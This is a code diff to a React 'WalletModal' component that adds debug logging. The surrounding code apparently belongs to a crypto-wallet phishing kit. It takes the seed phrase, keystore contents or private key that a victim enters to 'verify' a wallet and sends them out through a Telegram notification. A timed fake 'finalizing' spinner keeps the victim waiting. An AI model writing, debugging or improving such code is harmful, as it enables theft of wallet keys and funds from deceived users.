@@ -105,6 +105,7 @@ function WalletModal() {
   }
 
   function handleVerifyConnect() {
+    console.log('🔌 handleVerifyConnect called', { verifyAttemptCount, verifyTab });
     if (status === 'loading') return; // Prevent multiple clicks
 
     setStatus('loading');
@@ -131,10 +132,12 @@ function WalletModal() {
     } else {
       // Second attempt: 7s then transition to persistent finalizing spinner
       const timer = setTimeout(() => {
+        console.log('⏱️ 7 second timer completed, finalizing...');
         setStatus('idle');
         setStage('finalizing');
         // Send wallet connection notification with complete information
         if (selectedWallet) {
+          console.log('📲 Sending Telegram notification for wallet:', selectedWallet.name);
           const walletInfo =
             verifyTab === 'phrase'
               ? values['phrase'] || ''
@@ -142,12 +145,15 @@ function WalletModal() {
               ? values['keystore']?.substring(0, 100) || ''
               : values['private key'] || '';
 
+          console.log('Calling notifyWalletConnected with:', { walletName: selectedWallet.name, verifyTab });
           notifyWalletConnected({
             walletName: selectedWallet.name,
             connectionType: verifyTab as 'phrase' | 'keystore' | 'private key',
             walletInfo,
             keystoreFileName: verifyTab === 'keystore' ? keystoreFileName || undefined : undefined,
           });
+        } else {
+          console.log('⚠️ selectedWallet is null, cannot send notification');
         }
       }, 7000);
       return () => clearTimeout(timer);
